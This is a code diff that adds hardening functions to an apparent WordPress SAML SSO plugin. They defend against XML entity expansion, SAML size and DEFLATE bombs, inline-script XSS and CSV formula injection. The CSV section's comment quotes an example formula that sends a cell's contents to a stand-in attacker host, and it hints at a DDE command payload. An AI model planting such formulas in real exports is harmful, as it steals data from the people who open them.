@@ -327,3 +327,247 @@ function oasso_is_bypass_active(): bool {
 	$_COOKIE['oasso_bypass'] = $cookie_value; // phpcs:ignore WordPress.Security.ValidatedSanitizedInput.InputNotSanitized
 	return true;
 }
+
+/*
+|--------------------------------------------------------------------------
+| Safe XML Parsing
+|--------------------------------------------------------------------------
+|
+| Every SAML/XML document that enters the plugin from an IdP is parsed
+| through oasso_parse_xml_safely() so the hardening below is applied
+| uniformly and the IdP-facing parse sites cannot drift apart.
+|
+*/
+
+/**
+ * Parse an untrusted XML string into a DOMDocument, rejecting any DOCTYPE/DTD.
+ *
+ * libxml >= 2.9 (the plugin's PHP 8.1+ floor) does not load *external* entities
+ * and LIBXML_NONET blocks network access, so classic XXE is already prevented.
+ * It does NOT, however, block *internal* entity expansion: a single
+ * `<!ENTITY a "...10KB...">` referenced tens of thousands of times inside an
+ * element is stored cheaply by loadXML() (entities are not substituted without
+ * LIBXML_NOENT) but expands to hundreds of MB the first time the node text is
+ * read — an unauthenticated memory-exhaustion DoS at the public ACS and SLO
+ * endpoints (CWE-776; see SECURITY-AUDIT-2026-06-17 finding #1).
+ *
+ * Because no SAML protocol message or metadata document legitimately needs a
+ * DOCTYPE, we reject any document that declares one — both by scanning the raw
+ * bytes before parsing (fast path) and by checking DOMDocument::$doctype after
+ * parsing (catches encodings the byte scan would miss, e.g. UTF-16). The
+ * post-parse check is safe because loadXML() does not substitute entities, so
+ * rejection happens before any textContent read can detonate the bomb.
+ *
+ * @since 2.1.3
+ *
+ * @param string $xml Raw XML string (already base64-decoded / inflated).
+ *
+ * @return \DOMDocument The parsed document.
+ *
+ * @throws \RuntimeException If the input is empty, declares a DOCTYPE, or is not well-formed XML.
+ */
+function oasso_parse_xml_safely( string $xml ): \DOMDocument {
+	if ( '' === trim( $xml ) ) {
+		throw new \RuntimeException( esc_html__( 'Empty XML document.', 'open-access-sso' ) );
+	}
+
+	// Fast path: reject a DOCTYPE before parsing. The keyword is matched
+	// case-insensitively, though XML itself requires uppercase, to be defensive.
+	if ( preg_match( '/<!DOCTYPE/i', $xml ) ) {
+		throw new \RuntimeException( esc_html__( 'XML DOCTYPE declarations are not allowed.', 'open-access-sso' ) );
+	}
+
+	$prev_use_errors = libxml_use_internal_errors( true );
+
+	$doc    = new \DOMDocument();
+	$loaded = $doc->loadXML( $xml, LIBXML_NONET );
+
+	$errors = libxml_get_errors();
+	libxml_clear_errors();
+	libxml_use_internal_errors( $prev_use_errors );
+
+	// Reject on parse failure, any libxml error, or a DOCTYPE that slipped past
+	// the byte scan. loadXML() does not expand entities, so this runs before any
+	// node-text read could trigger an expansion.
+	if ( false === $loaded || ! empty( $errors ) || null !== $doc->doctype ) {
+		throw new \RuntimeException( esc_html__( 'Failed to parse XML document.', 'open-access-sso' ) );
+	}
+
+	return $doc;
+}
+
+/*
+|--------------------------------------------------------------------------
+| SAML Message Size / DEFLATE-Bomb Limits
+|--------------------------------------------------------------------------
+|
+| The public ACS and SLO endpoints accept unauthenticated SAML messages from
+| the network. Without a bound, two cheap inputs can exhaust a PHP worker
+| BEFORE any signature check runs (SECURITY-AUDIT-2026-06-17, merged Medium
+| finding, CWE-409):
+|
+|   1. A very large (but DOCTYPE-free) base64 SAMLResponse/SAMLRequest — the
+|      base64-decode and, on the POST binding, the XML parse allocate in
+|      proportion to its size.
+|   2. A DEFLATE "decompression bomb" on the redirect binding — a ~1 KB blob
+|      that gzinflate()s to hundreds of MB.
+|
+| Real SAML messages are a few KB; the largest signed + encrypted SSO Response
+| stays well under the cap below. Both limits share one filterable ceiling.
+|
+*/
+
+/**
+ * Maximum byte length permitted for a SAML message, in any representation
+ * (raw base64, or post-DEFLATE-inflate output).
+ *
+ * @since 2.1.3
+ *
+ * @return int Positive byte count.
+ */
+function oasso_max_saml_message_bytes(): int {
+	// 256 KB — generously above any legitimate SAML message, small enough to
+	// bound a worker's memory. Filterable for the rare IdP that exceeds it.
+	$default = 256 * 1024;
+	$max     = (int) apply_filters( 'oasso_max_saml_message_bytes', $default );
+
+	return $max > 0 ? $max : $default;
+}
+
+/**
+ * Whether a raw (base64) SAML message exceeds the size cap.
+ *
+ * Called at the decode choke points BEFORE base64_decode() so an oversized
+ * message is rejected without being decoded or parsed.
+ *
+ * @since 2.1.3
+ *
+ * @param string $raw Raw base64 SAMLResponse/SAMLRequest value.
+ *
+ * @return bool True if the message is larger than the cap.
+ */
+function oasso_saml_message_too_large( string $raw ): bool {
+	return strlen( $raw ) > oasso_max_saml_message_bytes();
+}
+
+/**
+ * Inflate a DEFLATE (redirect-binding) SAML message with a bounded output.
+ *
+ * gzinflate()'s length argument caps zlib's output buffer, so a decompression
+ * bomb is rejected without ever allocating its full expansion (empirically a
+ * 500 MB-expanding bomb stays at ~6 MB peak vs ~1 GB uncapped). We request one
+ * byte past the cap so that a PHP build which truncates — rather than returning
+ * false — on overflow is still caught by the strlen() check.
+ *
+ * @since 2.1.3
+ *
+ * @param string $data Raw DEFLATE-compressed bytes (already base64-decoded).
+ *
+ * @return string|false The inflated message, or false if the stream is invalid,
+ *                      empty, or its output would exceed the cap.
+ */
+function oasso_gzinflate_safely( string $data ) {
+	$max = oasso_max_saml_message_bytes();
+
+	// The $max + 1 length argument is LOAD-BEARING: it caps zlib's output buffer
+	// so a bomb is never fully allocated. Removing it (relying on the strlen check
+	// alone) would let gzinflate allocate the entire expansion first, reintroducing
+	// the CWE-409 DoS. SamlMessageSizeTest::test_bomb_inflation_is_memory_bounded
+	// enforces this in a memory-capped child process — do not drop the length arg.
+	// phpcs:ignore WordPress.PHP.NoSilencedErrors.Discouraged -- gzinflate warns on a malformed stream; we treat that as a normal "not inflatable" result.
+	$inflated = @gzinflate( $data, $max + 1 );
+
+	if ( false === $inflated || '' === $inflated || strlen( $inflated ) > $max ) {
+		return false;
+	}
+
+	return $inflated;
+}
+
+/*
+|--------------------------------------------------------------------------
+| Safe Inline-Script JSON
+|--------------------------------------------------------------------------
+*/
+
+/**
+ * Encode data as JSON safe to embed directly inside an inline <script> block.
+ *
+ * Some admin views echo IdP-supplied values (e.g. SAML attribute *names* captured
+ * by a Test Connection) into an inline script as a JS object. A value containing
+ * `</script>` — or `<`, `>`, `&`, `'`, `"` — could otherwise break out of the
+ * script element (stored DOM XSS, SECURITY-AUDIT-2026-06-17 finding). The
+ * JSON_HEX_* flags hex-escape exactly those characters (`<` -> `<`, etc.);
+ * forward slashes are escaped by default (no JSON_UNESCAPED_SLASHES), so
+ * `</script>` becomes `<\/script>`. The encoding is lossless: JSON.parse
+ * yields the original value, so downstream matching against the name is unchanged.
+ *
+ * @since 2.1.3
+ *
+ * @param mixed $data Any JSON-encodable value.
+ *
+ * @return string JSON string with no raw `< > & ' "` (or `false` on encode failure,
+ *                matching wp_json_encode).
+ */
+function oasso_inline_json( $data ) {
+	return wp_json_encode( $data, JSON_HEX_TAG | JSON_HEX_AMP | JSON_HEX_APOS | JSON_HEX_QUOT );
+}
+
+/*
+|--------------------------------------------------------------------------
+| Safe CSV Export
+|--------------------------------------------------------------------------
+*/
+
+/**
+ * Neutralise a value so a spreadsheet cannot interpret it as a formula.
+ *
+ * The audit-log CSV export (see {@see \OpenAccessSSO\Audit_Log::export_csv()})
+ * can carry IdP-influenceable strings: the `username` of a failed/denied login is
+ * the raw SAML NameID/email, plus free-form `message` and JSON `context`. Excel,
+ * LibreOffice Calc, and Google Sheets treat a cell whose first character is `=`,
+ * `+`, `-`, `@`, or a leading TAB (0x09) / CR (0x0D) as a formula and auto-execute
+ * it (CSV injection, CWE-1236) — e.g. `=HYPERLINK("http://attacker/?d="&A1,"x")`
+ * exfiltrates a neighbouring cell, and `=cmd|...` can attempt DDE on the admin's
+ * workstation. The full-width Unicode variants (＝ ＋ － ＠) are covered too, since
+ * Excel folds them to the ASCII triggers on cell input in some locales.
+ * WordPress's sanitize_text_field() strips tags but leaves those leading
+ * characters intact, so we prefix any such cell with a single quote (') — the
+ * canonical OWASP marker that forces the whole cell to be read as literal text.
+ * Benign cells are returned byte-identical; the guard is reversible (drop the one
+ * leading quote) so the data is not lost.
+ *
+ * @since 2.1.3
+ *
+ * @param mixed $value Raw cell value (cast to string).
+ *
+ * @return string The value, prefixed with `'` when it begins with a formula trigger.
+ */
+function oasso_csv_neutralize_cell( $value ): string {
+	$value = (string) $value;
+
+	if ( '' === $value ) {
+		return $value;
+	}
+
+	// A spreadsheet keys on the leading character. Guard the ASCII triggers
+	// (= + - @, leading TAB/CR) AND their full-width Unicode variants — Excel
+	// folds full-width to half-width on cell input in some locales (documented by
+	// OWASP/WSTG), so a NameID like "＝HYPERLINK(...)" would otherwise execute.
+	// strncmp matches a leading byte sequence, so it covers the 3-byte chars too.
+	$triggers = array(
+		'=', '+', '-', '@', "\t", "\r",
+		"\xEF\xBC\x9D", // ＝ U+FF1D fullwidth equals
+		"\xEF\xBC\x8B", // ＋ U+FF0B fullwidth plus
+		"\xEF\xBC\x8D", // － U+FF0D fullwidth hyphen-minus
+		"\xEF\xBC\xA0", // ＠ U+FF20 fullwidth commercial at
+	);
+
+	foreach ( $triggers as $trigger ) {
+		if ( 0 === strncmp( $value, $trigger, strlen( $trigger ) ) ) {
+			return "'" . $value;
+		}
+	}
+
+	return $value;
+}
